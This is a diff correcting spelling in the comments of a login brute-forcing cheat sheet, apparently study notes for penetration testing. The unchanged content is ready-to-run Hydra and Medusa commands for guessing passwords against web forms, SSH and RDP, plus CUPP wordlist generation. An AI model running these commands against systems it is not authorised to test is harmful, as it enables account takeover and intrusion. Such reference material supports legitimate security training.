@@ -1,5 +1,5 @@
 hydra [login_options] [password_options] [attack_options] [service_options]
-# the generale command of hydra
+# the general command of hydra
 
 hydra -l admin -P /path/to/password_list.txt http://192.168.1.100 http-post-form "/login.php:user=^USER^&pass=^PASS^:F=incorrect"
 # for web form login
@@ -8,19 +8,19 @@ hydra -l root -P /path/to/password_list.txt ssh://192.168.1.100
 # we can change ssh to any supported service 
 
 hydra -l root -p toor -M targets.txt ssh
-# to set defrence target with same password
+# to set different targets with same password
 
 hydra -l admin -P passwords.txt www.example.com http-post-form "/login:user=^USER^&pass=^PASS^:S=302"
-# using POST form S mean success is code 302
+# using POST form S means success is code 302
 
 hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/seclists/Passwords/Common-Credentials/2023-200_most_used_passwords.txt 154.57.164.70 http-get / -s 44820   
 #using simple web login auth
 
 hydra -l administrator -x 6:8:abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789 192.168.1.100 rdp
-# to tell hydra to use 6 to 8 char with letters and numbers on an rdp server
+# to tell hydra to use 6 to 8 chars with letters and numbers on an rdp server
 
 medusa [target_options] [credential_options] -M module [module_options]
-# medusa command structer
+# medusa command structure
 
 medusa -h <IP> -n <PORT> -u sshuser -P 2023-200_most_used_passwords.txt -M ssh -t 3
 # attacking ssh
@@ -29,7 +29,7 @@ medusa -h <IP> -n <PORT> -u sshuser -P 2023-200_most_used_passwords.txt -M ssh -
 # to create a word list
 
 cupp -i
-# to use capp for password interactivly
+# to use CUPP for password interactively
 
 ==================================================================
 LOGIN BRUTE FORCING -- CHEAT SHEET (Hydra, Medusa, Wordlists)
